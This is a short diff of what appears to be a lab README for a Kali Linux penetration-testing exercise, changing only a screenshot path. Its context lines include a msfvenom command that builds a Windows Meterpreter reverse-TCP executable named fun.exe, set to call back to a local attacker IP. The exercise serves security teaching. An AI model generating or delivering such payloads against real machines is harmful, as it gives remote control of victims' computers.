@@ -25,8 +25,7 @@ Open terminal and try execute some kali linux commands
 
 Find the attackers ip address using ifconfig
 ## OUTPUT:
-![Alt text](<../Screenshot at 2026-11-19 04-39-15.png>)
-
+![Alt text](<Screenshot at 2026-11-19 04-39-15.png>)
 
 Create a malicious executable file fun.exe using msfvenom command
 msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.1.2 -f exe > fun.exe
